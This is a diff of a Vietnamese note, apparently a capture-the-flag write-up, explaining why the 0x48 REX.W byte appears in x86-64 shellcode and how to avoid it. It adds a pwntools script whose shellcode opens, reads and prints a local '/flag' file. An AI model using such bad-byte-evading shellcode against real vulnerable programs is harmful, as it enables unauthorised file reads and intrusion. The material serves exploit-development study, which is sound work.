@@ -1,4 +1,4 @@
-##I.TRONG SHELLCODE CÓ "H" 
+## I.TRONG SHELLCODE CÓ "H" 
 1. Vì sao byte 0x48 ('H') hay xuất hiện?
 
 Trên x86-64, mặc định các lệnh thao tác với thanh ghi 32-bit (eax, edi, esp...). Muốn dùng thanh ghi 64-bit (rax, rdi, rsp...) hoặc một số kiểu toán hạng đặc biệt (như mov qword ptr, sub rsp, imm32...), CPU cần một prefix REX.W = 0x48 đứng trước opcode để báo "operand size = 64-bit".
@@ -25,3 +25,41 @@ Khi bị cấm 1 byte cụ thể (ở đây là 0x48), chiến thuật chung là
 Hiểu byte đó sinh ra từ đâu (ở đây: REX.W prefix).
 Tìm instruction thay thế có cùng hiệu quả nhưng không cần prefix đó (push/pop thay vì mov r64, r64; chia DWORD+WORD thay vì QWORD).
 Luôn kiểm tra bảng disasm chương trình in ra để xác nhận bytes thực tế, không chỉ tin vào mnemonic.
+
+shellcode1: from pwn import *
+
+
+exe = ELF('1')
+p = process(exe.path)
+context.arch = 'amd64'
+#note:
+#1 Kiến trúc x86_64 không cho phép push trực tiếp một số lớn hơn 32-bit (chuỗi /flag\x00 của bạn dài khoảng 40-bit).
+
+#2 Hàm sys_open (rax = 2) yêu cầu rdi phải là một con trỏ (pointer) trỏ đến vùng nhớ chứa tên tệp, chứ không phải chứa trực 
+#tiếp giá trị của chuỗi đó.
+shellcode= asm('''
+    mov DWORD PTR [rsp], 0x616c662f
+    mov WORD PTR [rsp+4],0x0067
+    push rsp
+    pop rdi
+    mov eax, 0x02
+    xor edx,edx
+    xor esi,esi
+    syscall
+
+    push rsp
+    mov edi,eax
+    pop rsi
+    mov edx, 0x100
+    mov eax, 0
+    syscall
+
+    push rsp
+    pop rsi
+    mov edi, 1
+    mov edx, eax
+    mov eax, 0x1
+    syscall
+''')
+p.send(shellcode)
+p.interactive()
